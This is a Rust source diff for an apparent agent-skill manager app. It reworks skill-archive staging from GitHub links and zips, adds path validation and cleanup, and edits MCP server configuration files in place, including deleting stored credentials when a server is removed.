-        disclaimer: "Static checks can produce false positives and cannot prove a skill safe. Dependency checks use the public OSV service when network access is available; versions and private dependencies may not be fully represented. No skill files or scripts were executed.".into(),
+        disclaimer: SECURITY_DISCLAIMER.into(),
     })
 }
 
-fn extract_zip_archive(bytes: &[u8], destination: &Path) -> Result<(), String> {
+/// `strip_root` drops the single wrapper folder that GitHub puts around a repository.
+fn extract_zip_archive(bytes: &[u8], destination: &Path, strip_root: bool) -> Result<(), String> {
     const MAX_ENTRIES: usize = 2_000;
     const MAX_ENTRY_SIZE: u64 = 50 * 1024 * 1024;
     const MAX_TOTAL_SIZE: u64 = 200 * 1024 * 1024;
@@ -1719,6 +2068,14 @@ fn extract_zip_archive(bytes: &[u8], destination: &Path) -> Result<(), String> {
         let Some(relative_path) = entry.enclosed_name() else {
             continue;
         };
+        let relative_path = if strip_root {
+            relative_path.components().skip(1).collect()
+        } else {
+            relative_path
+        };
+        if relative_path.as_os_str().is_empty() {
+            continue;
+        }
         let out_path = destination.join(relative_path);
         if entry.is_dir() {
             fs::create_dir_all(out_path).map_err(|error| error.to_string())?;
@@ -1743,23 +2100,67 @@ fn extract_zip_archive(bytes: &[u8], destination: &Path) -> Result<(), String> {
     Ok(())
 }
 
-fn stage_archive_bytes(bytes: &[u8], source_key: &str) -> Result<Vec<StagedSkill>, String> {
-    let staging_root = app_dir()?.join("source-staging");
-    fs::create_dir_all(&staging_root).map_err(|error| error.to_string())?;
-    let staged_name = format!(
-        "{:x}-{}",
-        simple_hash(source_key),
-        std::time::SystemTime::now()
-            .duration_since(std::time::UNIX_EPOCH)
-            .map_err(|error| error.to_string())?
-            .as_millis()
-    );
-    let staged_root = staging_root.join(staged_name);
-    fs::create_dir_all(&staged_root).map_err(|error| error.to_string())?;
-    let result = (|| {
-        extract_zip_archive(bytes, &staged_root)?;
+/// Deletes staged previews, except `keep`. Only one preview is reviewed at a time.
+fn prune_staging(keep: Option<&Path>) {
+    let Ok(entries) = app_dir().and_then(|directory| {
+        fs::read_dir(directory.join("source-staging")).map_err(|error| error.to_string())
+    }) else {
+        return;
+    };
+    for entry in entries.flatten() {
+        if keep != Some(entry.path().as_path()) {
+            let _ = fs::remove_dir_all(entry.path());
+        }
+    }
+}
+
+/// Runs `stage` in a new staging folder. The folder is deleted if staging fails, and
+/// earlier previews are deleted once it succeeds.
+fn with_staging_folder(
+    stage: impl FnOnce(&Path) -> Result<Vec<StagedSkill>, String>,
+) -> Result<Vec<StagedSkill>, String> {
+    let nonce = SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .map_err(|error| error.to_string())?
+        .as_nanos();
+    let folder = app_dir()?.join("source-staging").join(nonce.to_string());
+    fs::create_dir_all(&folder).map_err(|error| error.to_string())?;
+    match stage(&folder) {
+        Ok(skills) => {
+            prune_staging(Some(&folder));
+            Ok(skills)
+        }
+        Err(error) => match fs::remove_dir_all(&folder) {
+            Ok(()) => Err(error),
+            Err(cleanup_error) => Err(format!(
+                "{error}; staging cleanup also failed: {cleanup_error}"
+            )),
+        },
+    }
+}
+
+/// `name` becomes the folder name of a skill at the archive root, and so its name when
+/// SKILL.md does not declare one. `repository_folder` is set for GitHub archives and
+/// limits the preview to that folder of the repository.
+fn stage_archive_bytes(
+    bytes: &[u8],
+    name: &str,
+    repository_folder: Option<&Path>,
+) -> Result<Vec<StagedSkill>, String> {
+    let name = match safe_destination_name(name) {
+        name if name.is_empty() => "skill".to_string(),
+        name => name,
+    };
+    with_staging_folder(|folder| {
+        let root = folder.join(name);
+        fs::create_dir_all(&root).map_err(|error| error.to_string())?;
+        extract_zip_archive(bytes, &root, repository_folder.is_some())?;
+        let search_root = root.join(repository_folder.unwrap_or(Path::new("")));
+        if !search_root.is_dir() {
+            return Err("The folder in this GitHub link does not exist in the repository".into());
+        }
         let mut skills = Vec::new();
-        for directory in find_skill_directories(&staged_root)? {
+        for directory in find_skill_directories(&search_root)? {
             if let Some(skill) = read_skill_metadata(&directory) {
                 let security_report = inspect_skill_path(&directory)?;
                 skills.push(StagedSkill {
@@ -1772,39 +2173,25 @@ fn stage_archive_bytes(bytes: &[u8], source_key: &str) -> Result<Vec<StagedSkill
             return Err("Archive does not contain any skill folders with SKILL.md".into());
         }
         Ok(skills)
-    })();
-    match result {
-        Ok(skills) => Ok(skills),
-        Err(error) => match fs::remove_dir_all(&staged_root) {
-            Ok(()) => Err(error),
-            Err(cleanup_error) => Err(format!(
-                "{error}; staging cleanup also failed: {cleanup_error}"
-            )),
-        },
-    }
+    })
 }
 
 fn stage_local_skill(source: &Path) -> Result<Vec<StagedSkill>, String> {
     if !source.is_dir() || !source.join("SKILL.md").is_file() {
         return Err("Select a skill directory containing SKILL.md".into());
     }
-    let staging_root = app_dir()?.join("source-staging");
-    fs::create_dir_all(&staging_root).map_err(|error| error.to_string())?;
-    let staged_root = staging_root.join(format!(
-        "local-{}",
-        std::time::SystemTime::now()
-            .duration_since(std::time::UNIX_EPOCH)
-            .map_err(|error| error.to_string())?
-            .as_millis()
-    ));
-    copy_directory(source, &staged_root)?;
-    let skill = read_skill_metadata(&staged_root)
-        .ok_or_else(|| "Could not read skill metadata".to_string())?;
-    let security_report = inspect_skill_path(&staged_root)?;
-    Ok(vec![StagedSkill {
-        skill,
-        security_report,
-    }])
+    with_staging_folder(|folder| {
+        // Keep the folder name: it is the skill's name when SKILL.md does not declare one.
+        let staged = folder.join(source.file_name().unwrap_or("skill".as_ref()));
+        copy_directory(source, &staged)?;
+        let skill = read_skill_metadata(&staged)
+            .ok_or_else(|| "Could not read skill metadata".to_string())?;
+        let security_report = inspect_skill_path(&staged)?;
+        Ok(vec![StagedSkill {
+            skill,
+            security_report,
+        }])
+    })
 }
 
 fn is_non_public_ip(ip: IpAddr) -> bool {
@@ -1974,7 +2361,9 @@ fn find_skill_directories(root: &Path) -> Result<Vec<PathBuf>, String> {
 fn github_repo_parts(url: &str) -> Result<(String, String), String> {
     let parsed =
         reqwest::Url::parse(url).map_err(|error| format!("Invalid repository URL: {error}"))?;
-    if parsed.scheme() != "https" || parsed.host_str() != Some("github.com") {
+    if parsed.scheme() != "https"
+        || !matches!(parsed.host_str(), Some("github.com" | "www.github.com"))
+    {
         return Err(
             "Only HTTPS GitHub repository URLs are supported for repository imports".into(),
         );
@@ -1992,15 +2381,56 @@ fn github_repo_parts(url: &str) -> Result<(String, String), String> {
     let owner = segments[0];
     let repository = segments[1].strip_suffix(".git").unwrap_or(segments[1]);
     let safe = |value: &str| {
-        !value.is_empty()
+        !["", ".", ".."].contains(&value)
             && value
                 .chars()
-                .all(|c| c.is_ascii_alphanumeric() || c == '-' || c == '_')
+                .all(|c| c.is_ascii_alphanumeric() || "-_.".contains(c))
     };
     if !safe(owner) || !safe(repository) {
         return Err("GitHub repository URL contains an invalid owner or repository name".into());
     }
     Ok((owner.into(), repository.into()))
+}
+
+/// Returns the URL-encoded parts after `/tree/` or `/blob/`: a branch, then a folder.
+fn github_tree_segments(url: &str) -> Result<Vec<String>, String> {
+    let parsed =
+        reqwest::Url::parse(url).map_err(|error| format!("Invalid repository URL: {error}"))?;
+    let mut segments = parsed
+        .path_segments()
+        .into_iter()
+        .flatten()
+        .filter(|segment| !segment.is_empty())
+        .skip(2);
+    let kind = segments.next();
+    let mut tree = segments.map(str::to_string).collect::<Vec<_>>();
+    match kind {
+        Some("tree") => Ok(tree),
+        Some("blob") => {
+            // A file link means the folder that contains the file.
+            tree.pop();
+            Ok(tree)
+        }
+        _ => Ok(Vec::new()),
+    }
+}
+
+fn decode_repository_folder(segments: &[String]) -> Result<PathBuf, String> {
+    let mut folder = PathBuf::new();
+    for segment in segments {
+        let decoded = percent_encoding::percent_decode_str(segment)
+            .decode_utf8()
+            .map_err(|_| "GitHub link contains an invalid folder name".to_string())?;
+        let mut components = Path::new(decoded.as_ref()).components();
+        if !matches!(
+            (components.next(), components.next()),
+            (Some(Component::Normal(_)), None)
+        ) {
+            return Err("GitHub link contains an invalid folder name".into());
+        }
+        folder.push(decoded.as_ref());
+    }
+    Ok(folder)
 }
 
 #[tauri::command]
@@ -2078,13 +2508,32 @@ async fn preview_github_source(repository_url: String) -> Result<Vec<StagedSkill
 fn preview_github_source_blocking(repository_url: String) -> Result<Vec<StagedSkill>, String> {
     let (owner, repository) = github_repo_parts(&repository_url)?;
     let token = get_github_token()?;
-    let bytes = download_https_archive(
-        &format!("https://api.github.com/repos/{owner}/{repository}/zipball"),
-        50 * 1024 * 1024,
-        "Universal-Agent-Skill-Manager/0.1",
-        token.as_deref(),
-    )?;
-    stage_archive_bytes(&bytes, &repository_url)
+    let tree = github_tree_segments(&repository_url)?;
+    let download = |reference: &[String]| {
+        let mut url = format!("https://api.github.com/repos/{owner}/{repository}/zipball");
+        for segment in reference {
+            url.push('/');
+            url.push_str(segment);
+        }
+        download_https_archive(
+            &url,
+            50 * 1024 * 1024,
+            "Universal-Agent-Skill-Manager/0.1",
+            token.as_deref(),
+        )
+    };
+    // Branch names can contain slashes, so extend the branch until GitHub finds it.
+    let mut branch_length = tree.len().min(1);
+    let bytes = loop {
+        match download(&tree[..branch_length]) {
+            Err(error) if error.contains("status 404") && branch_length < tree.len() => {
+                branch_length += 1;
+            }
+            result => break result?,
+        }
+    };
+    let folder = decode_repository_folder(&tree[branch_length..])?;
+    stage_archive_bytes(&bytes, &repository, Some(&folder))
 }
 
 #[tauri::command]
@@ -2119,7 +2568,8 @@ fn preview_local_archive_blocking(source_path: String) -> Result<Vec<StagedSkill
     if bytes.len() as u64 > 50 * 1024 * 1024 {
         return Err("Archive exceeds the 50 MB import safety limit".into());
     }
-    stage_archive_bytes(&bytes, &path.to_string_lossy())
+    let name = path.file_stem().unwrap_or_default().to_string_lossy();
+    stage_archive_bytes(&bytes, &name, None)
 }
 
 #[tauri::command]
@@ -2136,7 +2586,15 @@ fn preview_skill_archive_blocking(url: String) -> Result<Vec<StagedSkill>, Strin
         "Universal-Agent-Skill-Manager/0.1",
         None,
     )?;
-    stage_archive_bytes(&bytes, url.trim())
+    let name = reqwest::Url::parse(url.trim())
+        .ok()
+        .and_then(|url| {
+            let file = url.path_segments()?.next_back()?;
+            let file = percent_encoding::percent_decode_str(file).decode_utf8_lossy();
+            Some(file.trim_end_matches(".zip").to_string())
+        })
+        .unwrap_or_default();
+    stage_archive_bytes(&bytes, &name, None)
 }
 
 #[tauri::command]
@@ -2163,20 +2621,11 @@ fn install_staged_skill_blocking(staged_path: String) -> Result<Vec<Skill>, Stri
     }
     let skill = read_skill_metadata(&source)
         .ok_or_else(|| "Could not read staged skill metadata".to_string())?;
-    let destination_name = safe_destination_name(&skill.name);
-    if destination_name.is_empty() {
-        return Err("Skill name cannot be used as a storage folder name".into());
-    }
-    let destination = skill_storage.join(destination_name);
-    if destination.exists() {
-        return Err(format!(
-            "A skill named '{}' already exists in central storage",
-            skill.name
-        ));
-    }
+    let destination = new_skill_destination(&skill_storage, &skill.name)?;
     copy_directory(&source, &destination)?;
     let report = inspect_skill_path(&destination)?;
     persist_security_report(&report)?;
+    let _ = fs::remove_dir_all(&source);
     Ok(scan_central_skills(&skill_storage)?)
 }
 
@@ -2238,7 +2687,7 @@ fn get_security_reports() -> Result<Vec<SecurityReport>, String> {
                 skill_name: skill.name.clone(),
                 risk_level,
                 findings: serde_json::from_str(&json).map_err(|error| error.to_string())?,
-                disclaimer: "Static checks can produce false positives and cannot prove a skill safe. Dependencies are not checked against a vulnerability database, and no files or scripts were executed.".into(),
+                disclaimer: SECURITY_DISCLAIMER.into(),
             });
         }
     }
@@ -2291,7 +2740,7 @@ fn known_mcp_config_paths() -> Vec<(String, PathBuf)> {
 }
 
 fn read_mcp_configuration(path: &Path) -> Result<Vec<String>, String> {
-    let text = fs::read_to_string(path).map_err(|error| error.to_string())?;
+    let text = read_mcp_text(path)?;
     if is_toml_mcp_path(path) {
         let value: toml_edit::DocumentMut = text
             .parse()
@@ -2300,7 +2749,7 @@ fn read_mcp_configuration(path: &Path) -> Result<Vec<String>, String> {
         return match servers {
             Some(servers) => {
                 let servers = servers
-                    .as_table()
+                    .as_table_like()
                     .ok_or_else(|| "MCP server configuration must be a TOML table".to_string())?;
                 let mut names = servers
                     .iter()
@@ -2331,7 +2780,7 @@ fn read_mcp_configuration(path: &Path) -> Result<Vec<String>, String> {
 }
 
 fn read_mcp_server_details(path: &Path, label: &str) -> Result<Vec<McpServerDetail>, String> {
-    let text = fs::read_to_string(path).map_err(|error| error.to_string())?;
+    let text = read_mcp_text(path)?;
     let mut details = Vec::new();
     if is_toml_mcp_path(path) {
         let document: toml_edit::DocumentMut = text
@@ -2340,7 +2789,7 @@ fn read_mcp_server_details(path: &Path, label: &str) -> Result<Vec<McpServerDeta
         let servers = document
             .get("mcp_servers")
             .or_else(|| document.get("mcpServers"))
-            .and_then(toml_edit::Item::as_table);
+            .and_then(toml_edit::Item::as_table_like);
         if let Some(servers) = servers {
             let mut names = servers
                 .iter()
@@ -2348,7 +2797,7 @@ fn read_mcp_server_details(path: &Path, label: &str) -> Result<Vec<McpServerDeta
                 .collect::<Vec<_>>();
             names.sort();
             for name in names {
-                let server = servers.get(&name).and_then(toml_edit::Item::as_table);
+                let server = servers.get(&name).and_then(toml_edit::Item::as_table_like);
                 details.push(mcp_detail_from_toml(name, server, label));
             }
         }
@@ -2384,6 +2833,7 @@ fn mcp_detail_from_json(
         duplicate: false,
         compatible_agents: mcp_compatible_agents(label),
         credential_stored: false,
+        remote: server.is_some_and(|server| is_remote_mcp_server(|key| server.contains_key(key))),
         command: server
             .and_then(|server| server.get("command"))
             .and_then(serde_json::Value::as_str)
@@ -2406,7 +2856,7 @@ fn mcp_detail_from_json(
 
 fn mcp_detail_from_toml(
     name: String,
-    server: Option<&toml_edit::Table>,
+    server: Option<&dyn toml_edit::TableLike>,
     label: &str,
 ) -> McpServerDetail {
     let mut permissions = Vec::new();
@@ -2434,6 +2884,7 @@ fn mcp_detail_from_toml(
         duplicate: false,
         compatible_agents: mcp_compatible_agents(label),
         credential_stored: false,
+        remote: server.is_some_and(|server| is_remote_mcp_server(|key| server.contains_key(key))),
         command: server
             .and_then(|server| server.get("command"))
             .and_then(toml_edit::Item::as_str)
@@ -2561,7 +3012,7 @@ fn is_toml_mcp_path(path: &Path) -> bool {
 
 fn toml_mcp_servers_mut(
     value: &mut toml_edit::DocumentMut,
-) -> Result<&mut toml_edit::Table, String> {
+) -> Result<&mut dyn toml_edit::TableLike, String> {
     let key = if value.contains_key("mcpServers") {
         "mcpServers"
     } else {
@@ -2571,7 +3022,7 @@ fn toml_mcp_servers_mut(
         value[key] = toml_edit::Item::Table(toml_edit::Table::new());
     }
     value[key]
-        .as_table_mut()
+        .as_table_like_mut()
         .ok_or_else(|| "MCP server configuration must be a TOML table".to_string())
 }
 
@@ -2605,9 +3056,65 @@ fn ensure_registered_mcp_path(path: &Path) -> Result<(), String> {
     }
 }
 
-fn backup_and_write_json(path: &Path, value: &serde_json::Value) -> Result<(), String> {
-    let serialized = serde_json::to_vec_pretty(value).map_err(|error| error.to_string())?;
-    backup_and_write_contents(path, &serialized)
+const REMOTE_SERVER_KEYS: [&str; 3] = ["url", "serverUrl", "httpUrl"];
+
+fn is_remote_mcp_server(has_key: impl Fn(&str) -> bool) -> bool {
+    !has_key("command") && REMOTE_SERVER_KEYS.into_iter().any(has_key)
+}
+
+fn remote_mcp_server_error(name: &str) -> String {
+    format!(
+        "MCP server '{name}' connects to a URL, so it has no command to edit; change it in the configuration file"
+    )
+}
+
+/// Reads a configuration without the byte order mark that some Windows editors add.
+fn read_mcp_text(path: &Path) -> Result<String, String> {
+    let text = fs::read_to_string(path).map_err(|error| error.to_string())?;
+    Ok(text
+        .strip_prefix('\u{feff}')
+        .map(str::to_string)
+        .unwrap_or(text))
+}
+
+/// Edits `mcpServers` in place, so the rest of the file keeps its order, formatting, and
+/// exact numbers.
+fn edit_mcp_servers_json(
+    path: &Path,
+    create_missing: bool,
+    edit: impl FnOnce(&CstObject) -> Result<(), String>,
+) -> Result<(), String> {
+    let text = read_mcp_text(path)?;
+    // The editing parser is lenient; reject anything the configuration's owner may not read.
+    serde_json::from_str::<serde_json::Value>(&text)
+        .map_err(|error| format!("Invalid MCP configuration: {error}"))?;
+    let document = CstRootNode::parse(&text, &ParseOptions::default())
+        .map_err(|error| format!("Invalid MCP configuration: {error}"))?;
+    let root = document
+        .object_value()
+        .ok_or_else(|| "MCP configuration root must be a JSON object".to_string())?;
+    let servers = match root.get("mcpServers") {
+        Some(property) => property
+            .object_value()
+            .ok_or_else(|| "`mcpServers` must be a JSON object".to_string())?,
+        None if create_missing => root.object_value_or_set("mcpServers"),
+        None => return Err("No `mcpServers` object was found".into()),
+    };
+    edit(&servers)?;
+    backup_and_write_contents(path, document.to_string().as_bytes())
+}
+
+fn set_json_property(object: &CstObject, name: &str, value: CstInputValue) {
+    match object.get(name) {
+        Some(property) => property.set_value(value),
+        None => {
+            object.append(name, value);
+        }
+    }
+}
+
+fn json_strings(values: &[String]) -> CstInputValue {
+    CstInputValue::Array(values.iter().cloned().map(CstInputValue::String).collect())
 }
 
 fn backup_and_write_toml(path: &Path, value: &toml_edit::DocumentMut) -> Result<(), String> {
@@ -2632,7 +3139,15 @@ fn backup_and_write_contents(path: &Path, serialized: &[u8]) -> Result<(), Strin
     let displaced = parent.join(format!(".{file_name}.uasm-old-{timestamp}"));
     fs::copy(path, &backup)
         .map_err(|error| format!("Could not back up MCP configuration: {error}"))?;
-    if let Err(error) = fs::write(&temp, serialized) {
+    const BYTE_ORDER_MARK: &[u8] = b"\xef\xbb\xbf";
+    let has_byte_order_mark =
+        fs::read(&backup).is_ok_and(|original| original.starts_with(BYTE_ORDER_MARK));
+    let contents = if has_byte_order_mark {
+        [BYTE_ORDER_MARK, serialized].concat()
+    } else {
+        serialized.to_vec()
+    };
+    if let Err(error) = fs::write(&temp, contents) {
         let _ = fs::remove_file(&backup);
         return Err(format!("Could not stage MCP configuration update: {error}"));
     }
@@ -2798,7 +3313,7 @@ fn add_mcp_server(
     let path = PathBuf::from(path);
     ensure_registered_mcp_path(&path)?;
     if is_toml_mcp_path(&path) {
-        let text = fs::read_to_string(&path).map_err(|error| error.to_string())?;
+        let text = read_mcp_text(&path)?;
         let mut value: toml_edit::DocumentMut = text
             .parse()
             .map_err(|error| format!("Invalid MCP TOML configuration: {error}"))?;
@@ -2820,31 +3335,25 @@ fn add_mcp_server(
         backup_and_write_toml(&path, &value)?;
         return get_mcp_configurations();
     }
-    let mut value: serde_json::Value =
-        serde_json::from_slice(&fs::read(&path).map_err(|error| error.to_string())?)
-            .map_err(|error| format!("Invalid MCP configuration: {error}"))?;
-    let root = value
-        .as_object_mut()
-        .ok_or_else(|| "MCP configuration root must be a JSON object".to_string())?;
-    let servers = root
-        .entry("mcpServers")
-        .or_insert_with(|| serde_json::json!({}))
-        .as_object_mut()
-        .ok_or_else(|| "`mcpServers` must be a JSON object".to_string())?;
-    if servers.contains_key(name.trim()) {
-        return Err(format!(
-            "MCP server '{}' already exists in this configuration",
-            name.trim()
-        ));
-    }
-    servers.insert(
-        name.trim().to_string(),
-        serde_json::json!({
-            "command": command.trim(),
-            "args": args,
-        }),
-    );
-    backup_and_write_json(&path, &value)?;
+    edit_mcp_servers_json(&path, true, |servers| {
+        if servers.get(name.trim()).is_some() {
+            return Err(format!(
+                "MCP server '{}' already exists in this configuration",
+                name.trim()
+            ));
+        }
+        servers.append(
+            name.trim(),
+            CstInputValue::Object(vec![
+                (
+                    "command".into(),
+                    CstInputValue::String(command.trim().into()),
+                ),
+                ("args".into(), json_strings(&args)),
+            ]),
+        );
+        Ok(())
+    })?;
     get_mcp_configurations()
 }
 
@@ -2899,15 +3408,18 @@ fn update_mcp_server(
     let path = PathBuf::from(path);
     ensure_registered_mcp_path(&path)?;
     if is_toml_mcp_path(&path) {
-        let text = fs::read_to_string(&path).map_err(|error| error.to_string())?;
+        let text = read_mcp_text(&path)?;
         let mut value: toml_edit::DocumentMut = text
             .parse()
             .map_err(|error| format!("Invalid MCP TOML configuration: {error}"))?;
         let servers = toml_mcp_servers_mut(&mut value)?;
         let server = servers
             .get_mut(&name)
-            .and_then(toml_edit::Item::as_table_mut)
+            .and_then(toml_edit::Item::as_table_like_mut)
             .ok_or_else(|| format!("MCP server '{}' was not found or is not a table", name))?;
+        if is_remote_mcp_server(|key| server.contains_key(key)) {
+            return Err(remote_mcp_server_error(&name));
+        }
         server.insert("command", toml_edit::value(command.trim()));
         if let Some(args) = &args {
             let mut toml_args = toml_edit::Array::new();
@@ -2919,29 +3431,47 @@ fn update_mcp_server(
         backup_and_write_toml(&path, &value)?;
         return get_mcp_configurations();
     }
-    let mut value: serde_json::Value =
-        serde_json::from_slice(&fs::read(&path).map_err(|error| error.to_string())?)
-            .map_err(|error| format!("Invalid MCP configuration: {error}"))?;
-    let servers = value
-        .get_mut("mcpServers")
-        .and_then(serde_json::Value::as_object_mut)
-        .ok_or_else(|| "No editable `mcpServers` object was found".to_string())?;
-    let server = servers
-        .get_mut(&name)
-        .and_then(serde_json::Value::as_object_mut)
-        .ok_or_else(|| format!("MCP server '{}' was not found or is not an object", name))?;
-    server.insert(
-        "command".into(),
-        serde_json::Value::String(command.trim().into()),
-    );
-    if let Some(args) = args {
-        server.insert(
-            "args".into(),
-            serde_json::to_value(args).map_err(|error| error.to_string())?,
+    edit_mcp_servers_json(&path, false, |servers| {
+        let server = servers
+            .get(&name)
+            .and_then(|property| property.object_value())
+            .ok_or_else(|| format!("MCP server '{name}' was not found or is not an object"))?;
+        if is_remote_mcp_server(|key| server.get(key).is_some()) {
+            return Err(remote_mcp_server_error(&name));
+        }
+        set_json_property(
+            &server,
+            "command",
+            CstInputValue::String(command.trim().into()),
         );
-    }
-    backup_and_write_json(&path, &value)?;
+        if let Some(args) = &args {
+            set_json_property(&server, "args", json_strings(args));
+        }
+        Ok(())
+    })?;
     get_mcp_configurations()
+}
+
+fn delete_removed_server_credential(path: &Path, name: &str) -> Result<(), String> {
+    let entry = match keyring::Entry::new(
+        "Universal Agent Skill Manager",
+        &mcp_credential_account(path, name),
+    ) {
+        Ok(entry) => entry,
+        // Without a credential store, nothing can have been saved.
+        Err(keyring::Error::NoDefaultStore) => return Ok(()),
+        Err(error) => return Err(removed_server_credential_error(name, &error)),
+    };
+    match entry.delete_credential() {
+        Ok(()) | Err(keyring::Error::NoEntry) => Ok(()),
+        Err(error) => Err(removed_server_credential_error(name, &error)),
+    }
+}
+
+fn removed_server_credential_error(name: &str, error: &keyring::Error) -> String {
+    format!(
+        "MCP server '{name}' was removed, but its saved credential could not be deleted: {error}"
+    )
 }
 
 #[tauri::command]
@@ -2949,7 +3479,7 @@ fn remove_mcp_server(path: String, name: String) -> Result<Vec<McpConfiguration>
     let path = PathBuf::from(path);
     ensure_registered_mcp_path(&path)?;
     if is_toml_mcp_path(&path) {
-        let text = fs::read_to_string(&path).map_err(|error| error.to_string())?;
+        let text = read_mcp_text(&path)?;
         let mut value: toml_edit::DocumentMut = text
             .parse()
             .map_err(|error| format!("Invalid MCP TOML configuration: {error}"))?;
@@ -2958,20 +3488,60 @@ fn remove_mcp_server(path: String, name: String) -> Result<Vec<McpConfiguration>
             return Err(format!("MCP server '{}' was not found", name));
         }
         backup_and_write_toml(&path, &value)?;
+        delete_removed_server_credential(&path, &name)?;
         return get_mcp_configurations();
     }
-    let mut value: serde_json::Value =
-        serde_json::from_slice(&fs::read(&path).map_err(|error| error.to_string())?)
-            .map_err(|error| format!("Invalid MCP configuration: {error}"))?;
-    let servers = value
-        .get_mut("mcpServers")
-        .and_then(serde_json::Value::as_object_mut)
-        .ok_or_else(|| "No `mcpServers` object was found".to_string())?;
-    if servers.remove(&name).is_none() {
-        return Err(format!("MCP server '{}' was not found", name));
-    }
-    backup_and_write_json(&path, &value)?;
+    edit_mcp_servers_json(&path, false, |servers| {
+        servers
+            .get(&name)
+            .ok_or_else(|| format!("MCP server '{name}' was not found"))?
+            .remove();
+        Ok(())
+    })?;
+    delete_removed_server_credential(&path, &name)?;
     get_mcp_configurations()
+}
+
+/// Managed integrations as (skill ID, agent ID, installed path).
+fn installed_paths(conn: &Connection) -> Result<Vec<(String, String, PathBuf)>, String> {
+    let mut statement = conn
+        .prepare("SELECT skill_id, agent_id, path FROM installations")
+        .map_err(|error| error.to_string())?;
+    statement
+        .query_map([], |row| {
+            Ok((
+                row.get(0)?,
+                row.get(1)?,
+                PathBuf::from(plain_path(&row.get::<_, String>(2)?)),
+            ))
+        })
+        .map_err(|error| error.to_string())?
+        .collect::<Result<Vec<_>, _>>()
+        .map_err(|error| error.to_string())
+}
+
+/// Finds this skill in the agent's directory. A different skill can use the same folder
+/// name, so the folder must belong to this skill's integration or declare its name.
+fn installed_skill_path(
+    installations: &[(String, String, PathBuf)],
+    agent: &Agent,
+    skill: &Skill,
+) -> Option<PathBuf> {
+    let path = Path::new(agent.skill_path.as_ref()?).join(Path::new(&skill.path).file_name()?);
+    if !path.exists() {
+        return None;
+    }
+    let owners = installations
+        .iter()
+        .filter(|(_, agent_id, installed)| *agent_id == agent.id && *installed == path)
+        .map(|(skill_id, _, _)| skill_id)
+        .collect::<Vec<_>>();
+    let matches = if owners.is_empty() {
+        read_skill_metadata(&path).is_some_and(|installed| installed.name == skill.name)
+    } else {
+        owners.contains(&&skill.id)
+    };
+    matches.then_some(path)
 }
 
 #[tauri::command]
@@ -2981,23 +3551,16 @@ fn get_capability_matrix() -> Result<Vec<CapabilityEntry>, String> {
     let skills = scan_central_skills(&skills_root(&storage))?;
     let agents = detect_agents()?;
     let conn = db()?;
+    let installations = installed_paths(&conn)?;
     let mut entries = Vec::new();
     for skill in skills {
-        let skill_dir_name = Path::new(&skill.path).file_name().unwrap_or_default();
         for agent in &agents {
-            let installed_path = agent
-                .skill_path
-                .as_ref()
-                .map(|path| PathBuf::from(path).join(skill_dir_name));
             let global = agent.uses_global_directory;
-            let installed = installed_path.as_ref().is_some_and(|path| path.exists());
-            let managed: bool = conn
-                .query_row(
-                    "SELECT EXISTS(SELECT 1 FROM installations WHERE skill_id=?1 AND agent_id=?2)",
-                    params![skill.id, agent.id],
-                    |row| row.get(0),
-                )
-                .map_err(|error| error.to_string())?;
+            let installed_path = installed_skill_path(&installations, agent, &skill);
+            let installed = installed_path.is_some();
+            let managed = installations
+                .iter()
+                .any(|(skill_id, agent_id, _)| *skill_id == skill.id && *agent_id == agent.id);
             let status = if global {
                 "global"
             } else if managed && installed {
@@ -3047,11 +3610,7 @@ fn get_app_state() -> Result<AppState, String> {
     } else {
         Vec::new()
     };
-    let storage_size_bytes = storage
-        .as_deref()
-        .map(storage_usage_bytes)
-        .transpose()?
-        .unwrap_or(0);
+    let storage_size_bytes = storage.as_deref().map(storage_usage_bytes).unwrap_or(0);
     let agents = detect_agents()?;
     Ok(AppState {
         initialized: storage.is_some(),
@@ -3076,7 +3635,9 @@ fn set_storage_directory(app: tauri::AppHandle, path: String) -> Result<AppState
         )
         .map_err(|error| error.to_string())?;
     save_storage_path(&path)?;
-    update_storage_watcher(&app)?;
+    if let Err(error) = update_storage_watcher(&app) {
+        eprintln!("{error}");
+    }
     get_app_state()
 }
 
@@ -3139,6 +3700,45 @@ fn relocation_plans(
     Ok(plans)
 }
 
+/// Forgets integrations whose central skill was deleted outside UASM; nothing in the app
+/// could remove them. Copies stay in the agent's directory, and dangling links are deleted.
+fn release_missing_integrations(only_agent: Option<&str>) -> Result<(), String> {
+    if storage_path()?.is_none() {
+        return Ok(());
+    }
+    let conn = db()?;
+    let mut statement = conn
+        .prepare("SELECT skill_id, agent_id, path, source_path, method FROM installations")
+        .map_err(|error| error.to_string())?;
+    let records = statement
+        .query_map([], |row| {
+            Ok((
+                row.get::<_, String>(0)?,
+                row.get::<_, String>(1)?,
+                PathBuf::from(row.get::<_, String>(2)?),
+                PathBuf::from(row.get::<_, String>(3)?),
+                row.get::<_, String>(4)?,
+            ))
+        })
+        .map_err(|error| error.to_string())?
+        .collect::<Result<Vec<_>, _>>()
+        .map_err(|error| error.to_string())?;
+    for (skill_id, agent_id, path, source, method) in records {
+        if only_agent.is_some_and(|only| only != agent_id) || source.exists() {
+            continue;
+        }
+        if method == "link" && is_directory_link_to(&path, &source) {
+            remove_directory_link(&path)?;
+        }
+        conn.execute(
+            "DELETE FROM installations WHERE skill_id=?1 AND agent_id=?2",
+            params![skill_id, agent_id],
+        )
+        .map_err(|error| error.to_string())?;
+    }
+    Ok(())
+}
+
 #[tauri::command]
 fn move_storage_directory(app: tauri::AppHandle, path: String) -> Result<AppState, String> {
     let old_storage =
@@ -3154,6 +3754,7 @@ fn move_storage_directory(app: tauri::AppHandle, path: String) -> Result<AppStat
     if old_storage_root == destination_root {
         return get_app_state();
     }
+    release_missing_integrations(None)?;
     let active_integrations: i64 = db()?
         .query_row("SELECT COUNT(*) FROM installations", [], |row| row.get(0))
         .map_err(|error| error.to_string())?;
@@ -3237,7 +3838,9 @@ fn move_storage_directory(app: tauri::AppHandle, path: String) -> Result<AppStat
             "Could not activate the new storage location; the old library remains active: {error}"
         ));
     }
-    update_storage_watcher(&app)?;
+    if let Err(error) = update_storage_watcher(&app) {
+        eprintln!("{error}");
+    }
     get_app_state()
 }
 
@@ -3283,19 +3886,18 @@ fn create_storage_backup() -> Result<String, String> {
 }
 
 #[tauri::command]
-fn restore_storage_backup(backup_path: String) -> Result<AppState, String> {
+fn restore_storage_backup(backup_path: String) -> Result<RestoreResult, String> {
     let storage = storage_path()?.ok_or_else(|| "No central storage is configured".to_string())?;
-    let backups_root = storage
-        .join("Backups")
-        .canonicalize()
-        .map_err(|error| error.to_string())?;
     let backup = PathBuf::from(backup_path)
         .canonicalize()
